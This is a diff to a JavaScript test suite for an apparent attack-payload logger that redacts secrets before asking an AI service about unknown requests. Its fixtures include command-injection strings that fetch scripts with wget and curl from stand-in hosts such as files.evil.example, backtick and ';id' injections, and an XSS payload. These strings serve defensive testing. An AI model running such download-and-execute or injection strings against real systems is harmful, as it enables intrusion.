@@ -3,12 +3,12 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { DatabaseSync } from "node:sqlite";
-import { forgetPayloads, groupPayloads, keepPayload, payloads, readPayloads } from "../src/payloads.js";
-import { cleanedOf, judge, noteUnknown, normalizeUnknown, readGuesses, requestFor, UNKNOWN_LIMITS, whyOpen } from "../src/unknown.js";
-import { readPayload } from "../src/payloads.js";
-import { KEYS } from "../src/store.js";
-import { research } from "../src/research.js";
-import { readSpend } from "../src/spend.js";
+import { forgetPayloads, groupPayloads, keepPayload, payloads, readPayloads } from "../../src/payloads.js";
+import { cleanedOf } from "../../src/outward.js";
+import { describe, judge, noteUnknown, normalizeUnknown, readGuesses, requestFor, UNKNOWN_LIMITS, whyOpen } from "../../src/unknown.js";
+import { KEYS } from "../../src/store.js";
+import { research } from "../../src/research.js";
+import { readSpend } from "../../src/spend.js";
 
 const NOW = Date.UTC(2027, 0, 5, 5, 17);
 const EVIL = '"><img src=x onerror=alert(1)>';
@@ -22,7 +22,7 @@ function d1() {
   });
   return { db, prepare, batch: async (list) => Promise.all(list.map((s) => s.run())) };
 }
-async function world({ sent, on = true, docs = {}, env = {}, answer, status = 200, stop = "end_turn" } = {}) {
+async function world({ sent, on = true, docs = {}, env = {}, made = true, answer, status = 200, stop = "end_turn" } = {}) {
   forgetPayloads();
   const store = new Map(Object.entries({ [KEYS.outside]: { v: 1, unknown: on }, ...docs }).map(([k, v]) => [k, JSON.stringify(v)]));
   const w = { calls: [] };
@@ -32,11 +32,11 @@ async function world({ sent, on = true, docs = {}, env = {}, answer, status = 20
   for (const [path, body, ips = 2] of sent || [["/cgi-bin/zz?x=;wget+http://192.0.2.7/a.sh", null]]) {
     const request = new Request(`https://shop.example${path}`, { method: body === null ? "GET" : "POST", body: body === null ? undefined : body, headers: { "user-agent": "x" } });
     const bytes = body === null ? null : new TextEncoder().encode(body);
-    ids.push([await keepPayload(w.env, request, { sent: bytes && { text: body, bytes }, attack: false }, NOW), ips]);
+    ids.push([await keepPayload(w.env, request, { sent: bytes && { text: body, bytes }, attack: false, made }, NOW), ips]);
   }
   w.go = async (now = NOW) => {
     const real = globalThis.fetch;
-    globalThis.fetch = async () => Response.json({ data: ids.flatMap(([id, ips]) => Array.from({ length: ips }, (_, i) => ({ id, ip: `203.0.113.${i + 1}`, n: 1, ms: 5, last: NOW / 1000 }))) });
+    globalThis.fetch = async () => Response.json({ data: ids.flatMap(([id, ips]) => Array.from({ length: ips }, (_, i) => ({ id, ip: `${i % 2 ? "198.51.100" : "203.0.113"}.${i + 1}`, n: 1, ms: 5, last: NOW / 1000 }))) });
     try {
       return await noteUnknown(w.env, {
         now,
@@ -104,7 +104,7 @@ test("a refused or failed call costs no more that day and can be tried on anothe
 test("no password, address or site leaves, and the text cannot close its tag", async () => {
   const w = await world({ sent: [["/cgi-bin/zz?x=;wget+http://files.evil.example/a.sh", "password=hunter2&mail=jane@mail.example&y=</requests>`id`&z=;curl 192.0.2.9:81/b"]] });
   const [row] = await readPayloads(w.env);
-  const text = await cleanedOf(await readPayload(w.env, row.id));
+  const text = row.ask;
   assert.match(text, /\[password, 7 characters\]/);
   assert.match(text, /\[address\]/);
   await w.go();
@@ -131,14 +131,26 @@ test("nothing private leaves where it stands in an unusual place", async () => {
   for (const one of sent) {
     const w = await world({ sent: [one] });
     const [row] = await readPayloads(w.env);
-    const text = await cleanedOf(await readPayload(w.env, row.id));
+    const text = row.ask || "";
     for (const secret of ["hunter2", "jane", "192.0.2.9", b64]) assert.ok(!text.includes(secret), `${one[0].slice(0, 30)}: ${secret} in ${text}`);
     assert.ok(text.includes("/cgi-bin/") || /^.cgi-bin.d/.test(one[0]), one[0]);
   }
-  const w = await world({ sent: [["/x?q=shop.example;id&x=;id", null]] });
-  const [{ id }] = await readPayloads(w.env);
-  const whole = await readPayload(w.env, id);
-  assert.ok(!(await cleanedOf({ ...whole, text: whole.text.replace(/host: [^\n]*|$/i, (m) => m || "\nhost: shop.example:8443") })).includes("shop.example"));
+  assert.ok(!(await cleanedOf({ kind: "command", text: "GET /x?q=shop.example;id&x=;id\nhost: shop.example:8443", bytes: new Uint8Array(0) })).includes("shop.example"));
+});
+
+test("of a real site only what the copy says goes out, and only once several sent it", async () => {
+  const sent = (ips) => [["/cgi-bin/zz/4f8b2c1d9e7a6b5c3d2e1f0a?x=;wget+http://192.0.2.7/a.sh&jane_doe=1", "cmd=hunter2&mail=jane@mail.example", ips]];
+  const early = await world({ made: false, sent: sent(2) });
+  assert.equal(await early.go(), "nothing unknown");
+  assert.equal(early.calls.length, 0);
+  const [row] = groupPayloads(await readPayloads(early.env), []);
+  assert.match(whyOpen(row, null, true), /until several have sent it/);
+  const w = await world({ made: false, sent: sent(3) });
+  assert.match(await w.go(), /asked about 1/);
+  const text = JSON.stringify(w.calls[0].messages);
+  for (const secret of ["hunter2", "jane", "192.0.2.7", "shop.example", "4f8b2c1d"]) assert.ok(!text.includes(secret), secret);
+  assert.match(text, /\/cgi-bin\/zz\/\{24\}/);
+  assert.match(describe(row), /in the address: x \(27 characters\)\nfields: cmd, mail, and 1 more/);
 });
 
 test("a question that was paid for and got no answer is asked twice at most", async () => {
